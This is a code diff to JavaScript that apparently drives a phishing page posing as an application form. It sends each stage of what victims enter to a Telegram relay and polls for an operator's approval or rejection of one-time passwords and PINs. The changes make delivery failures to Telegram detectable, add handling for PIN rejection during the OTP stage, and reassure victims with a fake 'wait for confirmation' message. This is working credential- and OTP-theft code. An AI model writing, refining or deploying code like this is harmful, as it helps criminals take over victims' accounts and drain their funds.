@@ -108,7 +108,11 @@ async function sendToTelegram(stage, extra = {}) {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify(payload)
     });
-    return await res.json();
+    const data = await res.json();
+    if (!res.ok || data.ok === false || (data.telegram && data.telegram.ok === false)) {
+      return { ok: false, error: data.error || data.telegram?.description || "Telegram delivery failed" };
+    }
+    return data;
   } catch (err) {
     return { ok: false, simulated: true, error: err.message };
   }
@@ -219,6 +223,7 @@ function startPolling(expectedStage) {
       } else if (expectedStage === "otp4") {
         if (data.status === "approve_otp4") handleOtp4Approved();
         else if (data.status === "reject_otp4") handleOtp4Rejected();
+        else if (data.status === "reject_pin") handlePinRejected();
       } else if (expectedStage === "pin") {
         if (data.status === "approve_pin") handlePinApproved();
         else if (data.status === "reject_pin") handlePinRejected();
@@ -643,7 +648,7 @@ if (contactForm) {
     await sendToTelegram("final_contact_submitted", { reliableContact: val });
 
     if (contactReceipt) {
-      contactReceipt.textContent = "Approving...";
+      contactReceipt.textContent = "Submitted. Thanks for your application — wait for confirmation.";
       contactReceipt.classList.remove("hidden");
     }
   });
